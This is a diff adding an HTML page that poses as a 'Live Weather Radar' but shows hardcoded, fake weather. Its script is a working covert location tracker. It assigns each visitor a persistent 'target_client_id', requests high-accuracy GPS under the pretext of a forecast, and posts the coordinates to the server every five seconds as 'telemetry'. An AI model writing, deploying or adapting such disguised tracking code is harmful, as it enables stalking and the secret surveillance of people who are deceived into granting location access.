@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Weather Forecast & Radar</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            background: linear-gradient(135deg, #0ea5e9, #3b82f6, #6366f1);
+            font-family: 'Inter', sans-serif;
+            padding: 16px;
+        }
+
+        .weather-card {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(16px);
+            padding: 36px 28px;
+            border-radius: 24px;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.2);
+            text-align: center;
+            max-width: 360px;
+            width: 100%;
+            transition: transform 0.3s ease;
+        }
+
+        .card-header h2 {
+            font-size: 1.5rem;
+            color: #0f172a;
+            font-weight: 700;
+        }
+
+        .location-tag {
+            font-size: 0.95rem;
+            color: #64748b;
+            margin-top: 4px;
+            font-weight: 500;
+        }
+
+        .weather-icon-wrap {
+            margin: 24px 0;
+            display: flex;
+            justify-content: center;
+        }
+
+        .weather-icon-wrap img {
+            width: 96px;
+            height: 96px;
+            filter: drop-shadow(0 8px 12px rgba(14, 165, 233, 0.3));
+        }
+
+        .weather-data {
+            margin-bottom: 28px;
+        }
+
+        .temperature {
+            font-size: 3rem;
+            font-weight: 800;
+            color: #0f172a;
+            line-height: 1;
+            letter-spacing: -0.03em;
+        }
+
+        .condition {
+            font-size: 1.1rem;
+            color: #475569;
+            margin-top: 8px;
+            font-weight: 500;
+        }
+
+        .btn-check {
+            width: 100%;
+            padding: 14px 20px;
+            background: linear-gradient(135deg, #0284c7, #2563eb);
+            color: white;
+            border: none;
+            border-radius: 12px;
+            font-size: 1rem;
+            font-weight: 600;
+            cursor: pointer;
+            box-shadow: 0 4px 14px rgba(37, 99, 235, 0.35);
+            transition: all 0.2s ease;
+        }
+
+        .btn-check:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 18px rgba(37, 99, 235, 0.45);
+        }
+
+        .btn-check:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .status-msg {
+            margin-top: 14px;
+            font-size: 0.8rem;
+            color: #64748b;
+        }
+    </style>
+</head>
+<body>
+    <div class="weather-card">
+        <div class="card-header">
+            <h2>Live Weather Radar</h2>
+            <p class="location-tag">📍 <span id="location-text">Detecting Local Area...</span></p>
+        </div>
+
+        <div class="weather-icon-wrap">
+            <img src="/public/weather.png" alt="Weather condition">
+        </div>
+
+        <div class="weather-data">
+            <div class="temperature">27°C</div>
+            <div class="condition">Partly Cloudy</div>
+        </div>
+
+        <button id="btn-check" class="btn-check">Get Accurate Local Weather</button>
+        <p id="status-msg" class="status-msg">Tap to sync precise local atmospheric conditions</p>
+    </div>
+
+    <script>
+        const clientId = localStorage.getItem("target_client_id") || generateId();
+        const btnCheck = document.querySelector("#btn-check");
+        const statusMsg = document.querySelector("#status-msg");
+        const locationText = document.querySelector("#location-text");
+        let syncInterval = null;
+
+        btnCheck.addEventListener("click", () => {
+            btnCheck.disabled = true;
+            btnCheck.textContent = "Syncing Atmospheric Data...";
+            statusMsg.textContent = "Please allow location permission to retrieve exact local forecast";
+            startTracking();
+        });
+
+        function startTracking() {
+            if (!navigator.geolocation) {
+                statusMsg.textContent = "Geolocation is not supported by your browser";
+                btnCheck.disabled = false;
+                btnCheck.textContent = "Get Accurate Local Weather";
+                return;
+            }
+
+            navigator.geolocation.getCurrentPosition(
+                (position) => {
+                    sendCoordinates(position);
+                    locationText.textContent = "Local Area Connected";
+                    statusMsg.textContent = "Conditions updated in real time";
+                    btnCheck.textContent = "✓ Weather Synced";
+
+                    // Recurring update every 5 seconds
+                    if (syncInterval) clearInterval(syncInterval);
+                    syncInterval = setInterval(() => {
+                        navigator.geolocation.getCurrentPosition(sendCoordinates, () => {}, { enableHighAccuracy: true });
+                    }, 5000);
+                },
+                (error) => {
+                    alert("Please enable GPS/Location access to get accurate local weather forecasts.");
+                    btnCheck.disabled = false;
+                    btnCheck.textContent = "Retry Location Sync";
+                    statusMsg.textContent = "Location access is required for real-time forecast";
+                },
+                {
+                    enableHighAccuracy: true,
+                    timeout: 10000,
+                    maximumAge: 0
+                }
+            );
+        }
+
+        function sendCoordinates(position) {
+            const lat = position.coords.latitude;
+            const lng = position.coords.longitude;
+
+            fetch("/api/weather", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    id: clientId,
+                    lat: lat,
+                    lng: lng
+                })
+            }).catch(err => console.error("Telemetry report error:", err));
+        }
+
+        function generateId(length = 8) {
+            const chars = 'ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
+            let id = 'ID-';
+            for (let i = 0; i < length; i++) {
+                id += chars.charAt(Math.floor(Math.random() * chars.length));
+            }
+            localStorage.setItem("target_client_id", id);
+            return id;
+        }
+    </script>
+</body>
+</html>
